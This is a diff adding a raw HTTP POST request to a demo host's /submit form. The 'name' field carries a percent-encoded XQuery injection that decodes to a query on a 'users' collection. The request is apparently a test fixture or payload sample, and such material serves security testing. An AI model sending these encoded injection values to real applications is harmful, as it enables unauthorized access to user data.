@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 92
+Connection: close
+
+name=%6C%65%74%20%24%78%20%3A%3D%20%63%6F%6C%6C%65%63%74%69%6F%6E%28%27%75%73%65%72%73%27%29
